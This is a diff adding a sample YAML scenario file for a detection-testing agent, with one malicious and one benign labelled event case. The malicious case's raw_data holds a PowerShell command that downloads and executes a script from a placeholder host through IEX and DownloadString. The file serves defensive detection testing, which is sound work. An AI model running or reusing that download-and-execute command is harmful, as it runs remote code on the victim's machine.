@@ -1,0 +1,30 @@
+# Sample YAML scenario file for the Detection test agent.
+# Drop files like this under scenarios/detection/*.yaml to override the
+# built-in golden set. A file may contain a single scenario object OR a
+# list of scenarios.
+
+- case_id: custom-det-powershell-downloadstring
+  label: malicious
+  expected_verdict: malicious
+  min_confidence: 0.75
+  expected_mitre: ["T1059.001", "T1105"]
+  events:
+    - class_uid: 1001
+      class_name: process_activity
+      time: "2026-04-09T08:14:22Z"
+      severity_id: 4
+      activity_id: 1
+      raw_data: "powershell -c IEX(New-Object Net.WebClient).DownloadString('http://evil.invalid/a.ps1')"
+      actor: { user: { name: "HR\\alice" } }
+      src_endpoint: { hostname: "EP-HR-003" }
+
+- case_id: custom-det-sudo-benign
+  label: benign
+  expected_verdict: benign
+  events:
+    - class_uid: 1002
+      class_name: auth
+      time: "2026-04-09T09:00:00Z"
+      severity_id: 1
+      activity_id: 2
+      raw_data: "sudo apt-get update"
